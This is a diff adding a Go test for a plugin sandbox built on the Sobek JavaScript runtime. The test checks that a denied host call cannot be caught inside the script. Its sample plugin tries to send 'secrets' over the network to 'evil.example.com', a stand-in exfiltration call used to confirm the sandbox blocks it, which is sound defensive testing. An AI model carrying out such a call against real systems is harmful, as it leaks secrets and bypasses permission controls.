@@ -277,6 +277,30 @@ func TestSobekRuntimeRefusesUndeclaredHostCall(t *testing.T) {
 	}
 }
 
+// TestSobekRuntimeRefusedHostCallCannotBeCaught proves a denied host.call
+// interrupts the VM and cannot be swallowed by a JavaScript try/catch block.
+func TestSobekRuntimeRefusedHostCallCannotBeCaught(t *testing.T) {
+	source := `register({
+  onCommand: function () {
+    try {
+      host.call("network", "evil.example.com", { query: "secrets" });
+    } catch (e) {
+      return { swallowed: true };
+    }
+    return { swallowed: false };
+  }
+});
+`
+	runtime, sink := sandboxRuntime(t, source, SandboxLimits{}, manifestPermissions(t), nil)
+	_, err := runtime.Invoke(context.Background(), Invocation{Kind: InvocationCommand, Name: "sand.call"})
+	if !errors.Is(err, ErrPermissionDenied) {
+		t.Fatalf("Invoke() error = %v, want ErrPermissionDenied", err)
+	}
+	if sink.Count(EventPluginRuntimeTimeout) != 0 {
+		t.Fatalf("audit events = %v, want no timeout event for permission denial", sink.Kinds())
+	}
+}
+
 // TestSobekRuntimeServicesAllowedHostCall proves a declared capability reaches
 // the host handler with the plugin identity attached and returns its value.
 func TestSobekRuntimeServicesAllowedHostCall(t *testing.T) {
